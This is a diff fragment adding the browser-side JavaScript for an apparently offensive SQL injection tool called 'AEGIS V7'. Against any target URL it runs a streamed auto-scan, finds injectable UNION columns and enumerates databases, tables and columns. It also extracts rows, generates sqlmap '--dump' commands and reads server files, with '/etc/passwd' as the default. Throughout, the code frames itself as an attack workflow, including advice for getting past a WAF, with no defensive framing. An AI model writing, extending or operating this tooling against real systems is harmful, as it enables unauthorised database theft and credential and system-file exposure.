+                        '<div style="display:flex;justify-content:space-between;align-items:center;padding:7px 11px;background:rgba(0,0,0,0.3);border-bottom:1px solid rgba(255,255,255,0.05);">'+
+                        '<span style="color:#94a3b8;font-size:0.7rem;">#'+(hi+1)+' — '+_esc(h.desc)+'</span>'+
+                        '<div style="display:flex;gap:5px;align-items:center;">'+
+                        '<span style="font-size:0.67rem;font-weight:bold;color:'+sevColor+';border:1px solid '+sevColor+'44;padding:1px 5px;border-radius:3px;">'+(h.severity||'HIGH')+'</span>'+
+                        '<span style="font-size:0.67rem;color:#64748b;border:1px solid #374151;padding:1px 5px;border-radius:3px;">'+_esc(h.detection||h.type)+'</span>'+
+                        '<button onclick="document.getElementById(\'customPayload\').value='+loadPayload+';_log(\'[✓] Payload loaded\',\'var(--neon-blue)\');" style="padding:2px 8px;font-size:0.68rem;background:rgba(96,165,250,0.15);border:1px solid rgba(96,165,250,0.3);color:#93c5fd;border-radius:3px;cursor:pointer;font-family:monospace;">Load ↓</button>'+
+                        '</div></div>'+
+                        '<div style="padding:8px 12px;">'+
+                        '<div style="color:#a78bfa;font-size:0.76rem;word-break:break-all;margin-bottom:5px;"><span style="color:#475569;">Payload: </span>'+_esc(h.payload)+'</div>'+
+                        (h.db_type?'<div style="font-size:0.71rem;color:#94a3b8;margin-bottom:3px;"><span style="color:#475569;">DBMS: </span>'+_esc(h.db_type)+'</div>':'')+
+                        (h.evidence?'<div style="font-size:0.71rem;color:#f97316;margin-bottom:3px;word-break:break-all;"><span style="color:#475569;">Evidence: </span>'+_esc(h.evidence)+'</div>':'')+
+                        (h.snippet?'<div style="font-size:0.69rem;color:#64748b;background:rgba(0,0,0,0.4);padding:5px 8px;border-radius:3px;margin-bottom:5px;word-break:break-all;max-height:55px;overflow:hidden;"><span style="color:#374151;">Snippet: </span>'+_esc(h.snippet.substring(0,200))+'</div>':'')+
+                        '<div style="font-size:0.71rem;color:#22c55e;margin-top:3px;"><span style="color:#475569;">Next Step: </span>'+_esc(h.next_step)+'</div>'+
+                        '</div>';
+                    pane.appendChild(row);
+                });
+                panel.appendChild(pane);
+            });
+        }
+
+        // ── Column Finder Section in Report ─────────────────────────────────
+        var cf = data.col_finder;
+        if (cf && cf.col_count > 0) {
+            var cfPanel = document.createElement('div');
+            cfPanel.style.cssText = 'border-top:1px solid rgba(96,165,250,0.15);';
+
+            var colBadges = '';
+            if (cf.string_cols && cf.string_cols.length > 0) {
+                for (var ci=0; ci<cf.col_count; ci++) {
+                    var isVis = cf.string_cols.indexOf(ci) >= 0;
+                    colBadges += '<span style="display:inline-flex;align-items:center;justify-content:center;width:28px;height:28px;border-radius:4px;font-size:0.7rem;font-weight:bold;margin:2px;border:1px solid '+(isVis?'#22c55e44':'#374151')+';background:'+(isVis?'rgba(34,197,94,0.12)':'rgba(55,65,81,0.3)')+';color:'+(isVis?'#22c55e':'#475569')+'" title="'+(isVis?'Reflects strings — injectable':'Not string-injectable')+'">'+(ci+1)+(isVis?'✓':'')+'</span>';
+                }
+            } else {
+                for (var ci2=0; ci2<cf.col_count; ci2++) {
+                    colBadges += '<span style="display:inline-flex;align-items:center;justify-content:center;width:28px;height:28px;border-radius:4px;font-size:0.7rem;font-weight:bold;margin:2px;border:1px solid #374151;background:rgba(55,65,81,0.3);color:#475569;">'+(ci2+1)+'</span>';
+                }
+            }
+
+            var visLabel = cf.string_cols && cf.string_cols.length > 0
+                ? '<span style="color:#22c55e;font-weight:bold;">'+cf.string_cols.length+' string-injectable</span>'
+                : '<span style="color:#f59e0b;">none visible (use int/blind technique)</span>';
+
+            cfPanel.innerHTML =
+                '<div style="padding:12px 18px;background:rgba(34,197,94,0.06);border-bottom:1px solid rgba(34,197,94,0.12);">'+
+                '<div style="font-size:0.85rem;font-weight:bold;color:#22c55e;margin-bottom:8px;">🔎 AUTO COLUMN FINDER — VULNERABILITY MAP</div>'+
+                '<div style="display:flex;gap:20px;flex-wrap:wrap;font-size:0.78rem;margin-bottom:10px;">'+
+                '<span style="color:#94a3b8">Columns: <span style="color:#e2e8f0;font-weight:bold;">'+cf.col_count+'</span></span>'+
+                '<span style="color:#94a3b8">Visible: '+visLabel+'</span>'+
+                '<span style="color:#94a3b8">Method: <span style="color:#e2e8f0;">'+_esc(cf.method_used)+'</span></span>'+
+                '</div>'+
+                '<div style="margin-bottom:10px;"><div style="color:#64748b;font-size:0.7rem;margin-bottom:4px;">COLUMN MAP (✓ = reflects strings)</div>'+colBadges+'</div>'+
+                '</div>'+
+                // Payload grid
+                '<div style="padding:10px 18px;display:grid;grid-template-columns:1fr 1fr;gap:8px;">'+
+                _cfPayloadBox('🗄 DB / User / Version', cf.extraction_payload, '#60a5fa')+
+                _cfPayloadBox('📋 Table Enumeration', cf.table_payload, '#a78bfa')+
+                _cfPayloadBox('🏷 Database Name', cf.db_payload, '#34d399')+
+                _cfPayloadBox('📌 Version', cf.version_payload, '#f59e0b')+
+                '</div>';
+
+            panel.appendChild(cfPanel);
+        } else if (cf && cf.col_count === 0 && data.total_hits > 0) {
+            var cfFail = document.createElement('div');
+            cfFail.style.cssText = 'border-top:1px solid rgba(245,158,11,0.2);padding:12px 18px;background:rgba(245,158,11,0.04);';
+            cfFail.innerHTML = '<div style="color:#f59e0b;font-size:0.8rem;">🔎 <strong>Column Finder:</strong> UNION method blocked by WAF or not applicable — use boolean/time-based blind extraction instead.</div>';
+            panel.appendChild(cfFail);
+        }
+
+        var hc = document.getElementById('hackbarConsole');
+        hc.parentNode.insertBefore(panel, hc.nextSibling);
+        setTimeout(function(){ panel.scrollIntoView({behavior:'smooth',block:'start'}); },200);
+    }
+
+    function _cfPayloadBox(label, payload, color) {
+        if (!payload) return '';
+        var safe = _esc(payload);
+        var js   = JSON.stringify(payload);
+        return '<div style="background:rgba(0,0,0,0.35);border:1px solid rgba(255,255,255,0.07);border-radius:5px;padding:9px 11px;">'+
+               '<div style="color:'+color+';font-size:0.72rem;font-weight:bold;margin-bottom:5px;">'+label+'</div>'+
+               '<div style="color:#c4b5fd;font-size:0.68rem;word-break:break-all;line-height:1.4;margin-bottom:7px;">'+safe+'</div>'+
+               '<button onclick="document.getElementById(\'customPayload\').value='+js.replace(/'/g, "&#39;")+';_log(\'[✓] Payload loaded → \' + '+js.replace(/'/g, "&#39;")+'.substring(0,50),\'var(--neon-blue)\');" '+
+               'style="padding:2px 9px;font-size:0.67rem;background:rgba(96,165,250,0.12);border:1px solid rgba(96,165,250,0.25);color:#93c5fd;border-radius:3px;cursor:pointer;font-family:monospace;">'+
+               'Load ↓</button>'+
+               '</div>';
+    }
+
+    // ── URL Param Auto-Detection ──────────────────────────────────────
+    function autoDetectParams(urlStr) {
+        const dropdown = document.getElementById('paramDropdown');
+        const badge = document.getElementById('paramDetectBadge');
+        const paramIn = document.getElementById('targetParam');
+        try {
+            const u = new URL(urlStr);
+            const keys = [...u.searchParams.keys()];
+            if (keys.length === 0) {
+                dropdown.style.display = 'none';
+                badge.style.display = 'none';
+                return;
+            }
+            dropdown.innerHTML = keys.map(k => `<option value="${k}">${k}</option>`).join('');
+            dropdown.style.display = 'block';
+            badge.style.display = 'inline';
+            // Auto-fill with first param if field is empty
+            if (!paramIn.value) paramIn.value = keys[0];
+        } catch (e) {
+            dropdown.style.display = 'none';
+            badge.style.display = 'none';
+        }
+    }
+    // Run on page load if URL is pre-filled (e.g. after form submit)
+    window.currentScanMode = 'normal';
+    function setScanMode(mode) {
+        window.currentScanMode = mode;
+        const nBtn = document.getElementById('modeNormalBtn');
+        const aBtn = document.getElementById('modeAggressiveBtn');
+        if (mode === 'normal') {
+            nBtn.classList.add('active-normal');
+            aBtn.classList.remove('active-aggressive');
+        } else {
+            aBtn.classList.add('active-aggressive');
+            nBtn.classList.remove('active-normal');
+        }
+    }
+    (function () { autoDetectParams(document.getElementById('targetUrl').value); })();
+
+    // ── Auto Scan (deep SQLi scan, same engine as homepage deep scan) ──────────
+    var _autoScanES = null;
+
+    async function runAutoScan() {
+        var u = document.getElementById('targetUrl').value.trim();
+        var p = document.getElementById('targetParam').value.trim();
+        var m = document.getElementById('httpMethod').value;
+        var pb = document.getElementById('postBodyData');
+        var postBody = pb ? pb.value.trim() : '';
+
+        if (!u) { _clearLogs(); return _log('[!] Target URL is required.', 'var(--neon-danger)'); }
+        try { new URL(u); } catch (_) { _clearLogs(); return _log('[!] Invalid URL. Include http:// or https://', 'var(--neon-danger)'); }
+
+        // Stop any existing stream
+        if (_autoScanES) { _autoScanES.close(); _autoScanES = null; }
+
+        var mode = window.currentScanMode || 'normal';
+
+        _clearLogs();
+        _log('╔══════════════════════════════════════════════════╗', 'var(--neon-blue)');
+        _log('║   🤖  AUTO SCAN — DEEP SQL INJECTION ENGINE      ║', 'var(--neon-blue)');
+        _log('╚══════════════════════════════════════════════════╝', 'var(--neon-blue)');
+        _log('[*] Target : ' + u);
+        _log('[*] Param  : ' + (p || 'auto-detect'));
+        _log('[*] Method : ' + m);
+        _log('[*] Mode   : ' + mode.toUpperCase() + ' Mode');
+        _log('─────────────────────────────────────────────────────');
+
+        var params = new URLSearchParams({ url: u, param: p, method: m, post_body: postBody, mode: mode });
+        _autoScanES = new EventSource('/api/sql/auto_scan?' + params.toString());
+
+        _autoScanES.onmessage = function(e) {
+            try {
+                var d = JSON.parse(e.data);
+
+                if (d.status === 'progress') {
+                    _log(d.message, '#94a3b8');
+
+                } else if (d.status === 'hit') {
+                    var sev = d.severity || 'HIGH';
+                    var sevColor = sev === 'CRITICAL' ? '#dc2626' : 'var(--neon-danger)';
+                    _log('', '');
+                    _log('╔══════════════════════════════════════════════════╗', sevColor);
+                    _log('║  💀  SQL INJECTION CONFIRMED                     ║', sevColor);
+                    _log('║  Type    : ' + (d.payload_type || d.type || '').padEnd(38) + '║', sevColor);
+                    _log('║  DB      : ' + (d.db_type || 'Unknown').padEnd(38) + '║', sevColor);
+                    _log('║  Param   : ' + (d.parameter || '').padEnd(38) + '║', sevColor);
+                    _log('║  Severity: ' + sev.padEnd(38) + '║', sevColor);
+                    _log('╚══════════════════════════════════════════════════╝', sevColor);
+                    _log('  Payload  : ' + (d.payload || ''), '#fbbf24');
+                    _log('  Evidence : ' + (d.error_message || d.evidence || ''), '#f97316');
+                    if (d.evidence_snippet) {
+                        var pre = document.createElement('pre');
+                        pre.style.cssText = 'background:#0a0a0f;border:1px solid #374151;padding:6px 10px;margin:4px 0;font-size:0.72rem;color:#fbbf24;border-radius:4px;overflow-x:auto;white-space:pre-wrap;word-break:break-all;';
+                        pre.textContent = d.evidence_snippet;
+                        document.getElementById('hackbarLogs').appendChild(pre);
+                        document.getElementById('hackbarConsole').scrollTop = 9999;
+                    }
+
+                } else if (d.status === 'completed') {
+                    _autoScanES.close(); _autoScanES = null;
+                    _log('─────────────────────────────────────────────────────');
+                    var total = d.total_hits || 0;
+                    var tested = d.tested || 0;
+                    
+                    if (total > 0) {
+                        _log('✅ SCAN COMPLETE — ' + total + ' vulnerability(s) confirmed across ' + tested + ' payloads tested.', 'var(--neon-success)');
+                    } else {
+                        _log('✅ SCAN COMPLETE — No SQLi found across ' + tested + ' payloads. Target may be patched or WAF-protected.', '#22c55e');
+                    }
+
+                    // If auto-crawl discovered a different URL/param, sync them into the UI
+                    if (d.url && d.url !== u) {
+                        document.getElementById("targetUrl").value = d.url;
+                        autoDetectParams(d.url);
+                    }
+                    if (d.param && d.param !== p) {
+                        document.getElementById("targetParam").value = d.param;
+                    }
+
+                    // Render beautiful classified vulnerability report and interactive column map widget
+                    var old = document.getElementById('autoScanReport'); if (old) old.remove();
+                    _buildAutoScanReport(d);
+
+                } else if (d.status === 'error') {
+                    _autoScanES.close(); _autoScanES = null;
+                    _log('[!] Error: ' + d.message, 'var(--neon-danger)');
+                }
+            } catch(ex) { _log('[!] Parse error: ' + ex, '#ef4444'); }
+        };
+
+        _autoScanES.onerror = function() {
+            _log('[!] Stream connection lost.', 'var(--neon-danger)');
+            if (_autoScanES) { _autoScanES.close(); _autoScanES = null; }
+        };
+    }
+
+    // ═══ AEGIS V7 ENGINE LOGIC ═══
+    function togglePhase(id) {
+        var body = document.getElementById(id);
+        var chev = document.getElementById('chev-' + id);
+        if (body.classList.contains('open')) {
+            body.classList.remove('open');
+            chev.classList.remove('open');
+        } else {
+            body.classList.add('open');
+            chev.classList.add('open');
+        }
+    }
+
+    function _runPhaseSSE(urlParams, outId, progId, onResult) {
+        var out = document.getElementById(outId);
+        var prog = document.getElementById(progId);
+        if (out) out.textContent = "⟳ Connecting...";
+        if (prog) prog.style.width = "10%";
+        
+        var es = new EventSource(urlParams);
+        es.onmessage = function(e) {
+            try {
+                var d = JSON.parse(e.data);
+                if (d.type === 'log') {
+                    if (out) out.textContent += "\n" + d.msg;
+                    if (prog && parseInt(prog.style.width) < 90) prog.style.width = parseInt(prog.style.width) + 5 + "%";
+                } else if (d.type === 'progress') {
+                    // Update last line
+                    if (out) {
+                        var lines = out.textContent.split('\n');
+                        if (lines[lines.length-1].trim().startsWith(d.msg.split(':')[0].trim())) {
+                            lines[lines.length-1] = d.msg;
+                            out.textContent = lines.join('\n');
+                        } else {
+                            out.textContent += "\n" + d.msg;
+                        }
+                    }
+                } else if (d.type === 'final_result') {
+                    if (prog) prog.style.width = "100%";
+                    if (onResult) onResult(d);
+                    es.close();
+                } else if (d.type === 'result') {
+                    if (out) out.textContent += "\n    → " + d.label + " = '" + d.value + "'";
+                }
+                if (out) out.scrollTop = out.scrollHeight;
+            } catch(e) {}
+        };
+        es.onerror = function() {
+            if (out) out.textContent += "\n[!] Connection closed or error.";
+            es.close();
+        };
+    }
+
+    function runPhase1() {
+        var u = document.getElementById('p1url').value || document.getElementById('targetUrl').value;
+        var p = document.getElementById('p1param').value || document.getElementById('targetParam').value;
+        var d = document.getElementById('p1delay').value || 3;
+        _runPhaseSSE(`/api/aegis/phase1?url=${encodeURIComponent(u)}&param=${encodeURIComponent(p)}&delay=${d}`, 'p1out', 'p1prog', function(res) {
+            document.getElementById('p1result').innerHTML = `<div style="color:#4ade80;">[✓] Fingerprint Complete. DB: ${res.db} | Version: ${res.version}</div>`;
+        });
+    }
+
+    function runPhase2() {
+        var u = document.getElementById('p2url').value || document.getElementById('targetUrl').value;
+        var p = document.getElementById('p2param').value || document.getElementById('targetParam').value;
+        _runPhaseSSE(`/api/aegis/phase2?url=${encodeURIComponent(u)}&param=${encodeURIComponent(p)}`, 'p2out', 'p2prog', function(res) {
+            if (res.cols > 0) {
+                document.getElementById('p2result').innerHTML = `<div style="color:#4ade80;">[✓] Columns: ${res.cols} | String Pos: ${res.str_pos}</div>`;
+            } else {
+                document.getElementById('p2result').innerHTML = `<div style="color:#f87171;">[-] UNION extraction not possible.</div>`;
+            }
+        });
+    }
+
+    function runPhase3() {
+        var u = document.getElementById('p3url').value || document.getElementById('targetUrl').value;
+        var p = document.getElementById('p3param').value || document.getElementById('targetParam').value;
+        var q = document.getElementById('p3query').value;
+        if (q === 'custom') q = document.getElementById('p3custom').value;
+        var d = document.getElementById('p3delay').value || 3;
+        _runPhaseSSE(`/api/aegis/phase3?url=${encodeURIComponent(u)}&param=${encodeURIComponent(p)}&query=${encodeURIComponent(q)}&delay=${d}`, 'p3out', 'p3prog');
+    }
+
+    function runPhase4() {
+        var u = document.getElementById('p4url').value || document.getElementById('targetUrl').value;
+        var p = document.getElementById('p4param').value || document.getElementById('targetParam').value;
+        var d = document.getElementById('p4delay').value || 3;
+        var max = document.getElementById('p4maxtables').value || 10;
+        _runPhaseSSE(`/api/aegis/phase4?url=${encodeURIComponent(u)}&param=${encodeURIComponent(p)}&delay=${d}&max_tables=${max}`, 'p4out', 'p4prog', function(res) {
+            document.getElementById('p4result').innerHTML = `<div style="color:#4ade80;">[✓] Found ${res.tables.length} tables.</div>`;
+        });
+    }
+
+    function runPhase5() {
+        var u = document.getElementById('p5url').value || document.getElementById('targetUrl').value;
+        var p = document.getElementById('p5param').value || document.getElementById('targetParam').value;
+        var tbl = document.getElementById('p5table').value;
+        var d = document.getElementById('p5delay').value || 3;
+        if (!tbl) return alert('Enter table name');
+        _runPhaseSSE(`/api/aegis/phase5?url=${encodeURIComponent(u)}&param=${encodeURIComponent(p)}&table=${encodeURIComponent(tbl)}&delay=${d}`, 'p5out', 'p5prog', function(res) {
+            document.getElementById('p5result').innerHTML = `<div style="color:#4ade80;">[✓] Column enumeration complete.</div>`;
+        });
+    }
+
+    function runPhase6() {
+        var u = document.getElementById('p6url').value || document.getElementById('targetUrl').value;
+        var p = document.getElementById('p6param').value || document.getElementById('targetParam').value;
+        var tbl = document.getElementById('p6table').value;
+        var cols = document.getElementById('p6cols').value;
+        var d = document.getElementById('p6delay').value || 3;
+        var max = document.getElementById('p6maxrows').value || 5;
+        if (!tbl || !cols) return alert('Enter table and columns');
+        _runPhaseSSE(`/api/aegis/phase6?url=${encodeURIComponent(u)}&param=${encodeURIComponent(p)}&table=${encodeURIComponent(tbl)}&cols=${encodeURIComponent(cols)}&delay=${d}&max_rows=${max}`, 'p6out', 'p6prog', function(res) {
+            document.getElementById('p6result').innerHTML = `<div style="color:#4ade80;">[✓] Extraction complete.</div>`;
+        });
+    }
+
+    function generateSqlmap() {
+        var u = document.getElementById('p7url').value || document.getElementById('targetUrl').value;
+        var p = document.getElementById('targetParam').value || 'id';
+        var tech = document.getElementById('p7tech').value || 'T';
+        var db = document.getElementById('p7db').value;
+        var table = document.getElementById('p7table').value;
+        var cmd = `sqlmap -u "${u}?${p}=1" --batch --random-agent --technique=${tech}`;
+        if (db && table) cmd += ` -D ${db} -T ${table} --dump`;
+        else if (db) cmd += ` -D ${db} --tables`;
+        else cmd += ` --dbs`;
+        document.getElementById('p7out').textContent = cmd;
+    }
+    
+    function copySqlmap() {
+        navigator.clipboard.writeText(document.getElementById('p7out').textContent);
+        alert('Copied to clipboard');
+    }
+
+    function genPhase8() {
+        var u = document.getElementById('p8url') ? document.getElementById('p8url').value : document.getElementById('targetUrl').value;
+        var p = document.getElementById('p8param').value || document.getElementById('targetParam').value;
+        var file = document.getElementById('p8file').value || '/etc/passwd';
+        if (!document.getElementById('p8out')) {
+            var term = document.createElement('div');
+            term.className = 'expl-terminal';
+            term.id = 'p8out';
+            document.getElementById('p8chips').parentElement.appendChild(term);
+        }
+        _runPhaseSSE(`/api/aegis/phase8?url=${encodeURIComponent(u)}&param=${encodeURIComponent(p)}&file=${encodeURIComponent(file)}`, 'p8out', null);
+    }
+
+    function runPhase9() {
+        var u = document.getElementById('p9url').value || document.getElementById('targetUrl').value;
+        var p = document.getElementById('targetParam').value || 'id';
+        _runPhaseSSE(`/api/aegis/phase9?url=${encodeURIComponent(u)}&param=${encodeURIComponent(p)}`, 'p9out', 'p9prog');
+    }
+</script>
+{% endblock %}
